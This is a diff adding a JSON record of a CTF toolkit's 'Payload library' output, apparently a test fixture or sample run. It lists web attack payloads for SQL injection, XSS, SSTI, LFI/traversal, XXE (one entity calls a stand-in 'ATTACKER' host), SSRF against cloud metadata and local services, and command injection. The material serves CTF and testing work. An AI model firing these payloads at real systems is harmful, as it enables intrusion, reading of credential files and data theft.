@@ -1,0 +1,12 @@
+{
+  "tool": "Payload library",
+  "tool_id": "web.payloads",
+  "category": "Web",
+  "cli_command": "ctfkit-cli.exe run web.payloads --opt kind=sqli",
+  "ui_inputs": {
+    "Payload family": "sqli"
+  },
+  "stdout": "Payload library\n\n== SQL injection\n  '\n  \"\n  ' OR '1'='1\n  1' AND SLEEP(5)-- -\n  1 UNION SELECT NULL-- -\n  ' AND 1=1-- - / ' AND 1=2-- -\n\n== XSS\n  <script>alert(1)</script>\n  \"><svg onload=alert(1)>\n  javascript:alert(1)\n  <img src=x onerror=alert(1)>\n  '-alert(1)-'\n  {{constructor.constructor('alert(1)')()}}\n\n== SSTI detection\n  {{7*7}}\n  ${7*7}\n  #{7*7}\n  <%= 7*7 %>\n  {{7*'7'}}\n  {{config}}\n\n== LFI / traversal\n  ../../../../etc/passwd\n  ..%2f..%2f..%2fetc%2fpasswd\n  php://filter/convert.base64-encode/resource=index.php\n  /proc/self/environ\n  ....//....//etc/passwd\n  file:///etc/passwd\n\n== XXE\n  <!DOCTYPE x [<!ENTITY e SYSTEM \"file:///etc/passwd\">]><x>&e;</x>\n  <!DOCTYPE x [<!ENTITY % p SYSTEM \"http://ATTACKER/\">%p;]>\n  svg with <image xlink:href=\"file:///etc/passwd\">\n  blind: external DTD to your listener\n  php://filter wrapper inside entity\n  UTF-16 encoded body\n\n== SSRF\n  http://127.0.0.1:80\n  http://169.254.169.254/latest/meta-data/\n  http://[::1]:80\n  gopher://127.0.0.1:6379/_INFO\n  http://localhost:8080/admin\n  dict://127.0.0.1:11211/stat\n\n== Command injection\n  ; id\n  | id\n  && id\n  $(id)\n  `id`\n  %0a id\n\nDetection logic: compare a true/false pair (1=1 vs 1=2). A difference means the injection works.\n",
+  "ok": true,
+  "notes": "Payload library sqli | stdout truncated to 60 lines"
+}
